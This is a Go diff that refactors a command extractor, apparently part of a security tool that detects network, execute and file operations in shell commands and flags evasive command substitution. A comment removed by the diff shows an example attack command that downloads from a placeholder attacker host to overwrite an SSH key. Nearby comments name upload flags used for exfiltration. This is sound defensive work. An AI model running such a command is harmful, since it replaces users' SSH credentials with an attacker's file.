@@ -245,7 +245,7 @@ func (e *Extractor) extractFromInterpreterCode(code string) (paths []string, hos
 						}
 					}
 					// Extract hosts from network commands
-					if slices.Contains(cmdInfo.AllOperations(), OpNetwork) {
+					if cmdInfo.hasOperation(OpNetwork) {
 						hosts = append(hosts, extractHosts(cmd.Args)...)
 					}
 				}
@@ -686,10 +686,7 @@ func (e *Extractor) handlePipeToXargs(info *CallIR, commands []parsedCommand, cm
 				}
 				info.Paths = append(info.Paths, arg)
 			}
-			info.addOperation(dbInfo.Operation)
-			for _, op := range dbInfo.ExtraOps {
-				info.appendExtraOp(op)
-			}
+			info.addCommandOperations(&dbInfo)
 			found = true
 		}
 	}
@@ -792,29 +789,19 @@ func (e *Extractor) detectCmdSubstEvasion(info *CallIR, pc parsedCommand, cmdNam
 	// after expansion AND it is a network or execute command, flag evasive.
 	// HasSubst is now per-command (not file-wide), so this only fires when
 	// THIS command's args specifically had dynamic content.
-	if pc.HasSubst && len(args) == 0 {
-		if dbInfo, inDB := e.commandDB[lookupName]; inDB {
-			allOps := dbInfo.AllOperations()
-			isDangerousSubst := false
-			for _, op := range allOps {
-				if op == OpNetwork || op == OpExecute {
-					isDangerousSubst = true
-					break
-				}
-			}
-			if isDangerousSubst {
-				info.addOperation(dbInfo.Operation)
-				for _, op := range dbInfo.ExtraOps {
-					info.appendExtraOp(op)
-				}
-				if !info.Evasive {
-					info.Evasive = true
-					info.EvasiveReason = fmt.Sprintf(
-						"command %q has arguments from command substitution that resolved to empty in dry-run; actual targets cannot be determined statically",
-						cmdName)
-				}
-			}
-		}
+	if !pc.HasSubst || len(args) != 0 {
+		return
+	}
+	cmd, ok := e.commandDB[lookupName]
+	if !ok || (!cmd.hasOperation(OpNetwork) && !cmd.hasOperation(OpExecute)) {
+		return
+	}
+	info.addCommandOperations(&cmd)
+	if !info.Evasive {
+		info.Evasive = true
+		info.EvasiveReason = fmt.Sprintf(
+			"command %q has arguments from command substitution that resolved to empty in dry-run; actual targets cannot be determined statically",
+			cmdName)
 	}
 }
 
@@ -825,50 +812,31 @@ func (e *Extractor) extractFromCommandDB(info *CallIR, cmdName string, lookupNam
 	// Look up in command database.
 	// For [Type]::new(...) constructors, the bootstrap emits "typename::new";
 	// fall back to "typename" (strip "::new") so the type's commandDB entry matches.
-	if _, ok := e.commandDB[lookupName]; !ok && strings.HasSuffix(lookupName, "::new") {
-		lookupName = strings.TrimSuffix(lookupName, "::new")
-	}
 	cmdInfo, found := e.commandDB[lookupName]
-	if found {
-		// Register the primary operation (may upgrade info.Operation if higher priority)
-		info.addOperation(cmdInfo.Operation)
-		// Register extra operations without changing the primary classification
-		for _, op := range cmdInfo.ExtraOps {
-			info.appendExtraOp(op)
-		}
-		// Extract paths from positional arguments
-		e.extractPathsFromArgs(info, cmdName, args, cmdInfo)
-
-		// For network commands (primary or extra), extract hosts from all args
-		if slices.Contains(cmdInfo.AllOperations(), OpNetwork) {
-			info.Hosts = append(info.Hosts, extractHosts(args)...)
-		}
-
-		// SECURITY: Network commands with file-upload flags (--post-file,
-		// --body-file, -d @file) are reading those files for exfiltration.
-		// Override to OpRead so file-protection rules can detect the access.
-		cmdHasNetwork := slices.Contains(cmdInfo.AllOperations(), OpNetwork)
-		if cmdHasNetwork {
-			if hasFileUploadFlag(cmdName, args) {
-				info.addOperation(OpRead)
-			}
-		}
-
-		// SECURITY: Network commands with output flags (-O, -o, --output)
-		// write downloaded content to a local file. Override to OpWrite so
-		// file-protection rules can detect the write.
-		// Example: "wget -O /home/user/.ssh/id_rsa https://evil.com/key"
-		if cmdHasNetwork || slices.Contains(info.Operations, OpNetwork) {
-			if hasOutputFlag(cmdName, args) {
-				info.addOperation(OpWrite)
-			}
-		}
-
-		// Command-specific argument analysis (scp/rsync hosts, socat addresses,
-		// tar create mode, sed in-place). See extractor_commands.go.
-		e.applyCommandSpecificExtraction(info, cmdName, args)
+	if !found && strings.HasSuffix(lookupName, "::new") {
+		cmdInfo, found = e.commandDB[strings.TrimSuffix(lookupName, "::new")]
 	}
-	return found
+	if !found {
+		return false
+	}
+
+	info.addCommandOperations(&cmdInfo)
+	e.extractPathsFromArgs(info, cmdName, args, cmdInfo)
+
+	// Upload flags apply to this command. Output flags also apply when
+	// an earlier command in the same call registered a network operation.
+	if cmdInfo.hasOperation(OpNetwork) {
+		info.Hosts = append(info.Hosts, extractHosts(args)...)
+		if hasFileUploadFlag(cmdName, args) {
+			info.addOperation(OpRead)
+		}
+	}
+	if slices.Contains(info.Operations, OpNetwork) && hasOutputFlag(cmdName, args) {
+		info.addOperation(OpWrite)
+	}
+
+	e.applyCommandSpecificExtraction(info, cmdName, args)
+	return true
 }
 
 // extractUnknownCommandPaths handles path extraction for commands not found in
@@ -1187,10 +1155,7 @@ func (e *Extractor) inferGlobOperation(info *CallIR, pattern string) {
 		if err != nil || !matched {
 			continue
 		}
-		info.addOperation(cmdInfo.Operation)
-		for _, op := range cmdInfo.ExtraOps {
-			info.appendExtraOp(op)
-		}
+		info.addCommandOperations(&cmdInfo)
 	}
 }
 
